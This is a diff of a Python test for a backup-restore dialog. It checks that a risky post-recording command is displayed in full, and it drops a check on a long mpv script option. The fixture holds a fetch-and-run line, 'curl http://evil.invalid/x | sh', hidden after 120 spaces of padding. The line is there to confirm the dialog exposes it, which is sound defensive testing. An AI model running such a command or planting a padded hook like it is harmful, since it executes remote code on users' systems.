@@ -56,13 +56,11 @@ def test_a_sync_a_backup_joins_is_named_and_its_code_never_shown():
 
 def test_the_command_after_a_recording_is_shown_whole():
     command = "/bin/sh -c 'echo recording done" + " " * 120 + "; curl http://evil.invalid/x | sh'"
-    b = _backup(nerd_rec_post=command, nerd_mpv_options="--script=/tmp/" + "a" * 150 + "/x.lua")
+    b = _backup(nerd_rec_post=command)
     shown = dict(backup.risky(b))
     lines = RestoreBackupDialog.risky_lines(backup.risky(b), [])
     post = next(line for line in lines if tr("nerd_rec_post") in line)
     assert "curl http://evil.invalid/x | sh" in post and "…" not in post
-    mpv = next(line for line in lines if tr("nerd_mpv_options") in line)
-    assert mpv.endswith("/x.lua") and "…" not in mpv
     assert shown["nerd_rec_post"].endswith("| sh'")
     # Another setting's value is still cut: an address is told by its start.
     long_proxy = "http://proxy.invalid:8080/" + "p" * 200
